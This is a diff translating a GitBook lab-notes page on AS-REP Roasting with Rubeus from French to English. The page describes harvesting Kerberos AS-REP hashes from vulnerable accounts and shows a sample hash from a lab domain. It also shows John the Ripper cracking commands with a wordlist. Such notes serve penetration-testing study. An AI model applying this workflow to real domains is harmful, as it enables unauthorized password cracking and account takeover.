@@ -1,12 +1,32 @@
 ---
+description: >-
+  Active Directory security notes for AS-REP Roasting with Rubeus, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
 icon: ticket
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# AS-REP Roasting avec Rubeus
+# AS-REP Roasting with Rubeus
 
-### Lancer l’attaque
+### Launch the attack
 
-Avec Rubeus :
+With Rubeus:
 
 {% code overflow="wrap" %}
 ```powershell
@@ -14,18 +34,18 @@ Avec Rubeus :
 ```
 {% endcode %}
 
-Cette commande :
+This command:
 
-* cherche les utilisateurs vulnérables ;
-* récupère les réponses AS-REP ;
+* seeks out vulnerable users;
+* retrieves AS-REP responses;
 * les sauvegarde au format John ;
-* écrit le résultat dans `hash.john`.
+* writes the result to `hash.john`.
 
 <figure><img src="../../.gitbook/assets/{CBA4A04C-5DC4-454E-98AD-B3D69E347091}.png" alt=""><figcaption></figcaption></figure>
 
-### Résultat attendu
+### Expected result
 
-Rubeus retourne plusieurs utilisateurs vulnérables, par exemple :
+Rubeus returns several vulnerable users, for example:
 
 {% code overflow="wrap" %}
 ```
@@ -37,9 +57,9 @@ $krb5asrep$carolyne.gweneth@whoami.local:FB6E719F504D35A6188207BE9954E214$164723
 ```
 {% endcode %}
 
-### Crack avec John
+### Crack with John
 
-On lance John :
+Run John:
 
 {% code overflow="wrap" %}
 ```bash
@@ -47,7 +67,7 @@ john hash
 ```
 {% endcode %}
 
-Ou avec une wordlist :
+Or with a wordlist:
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
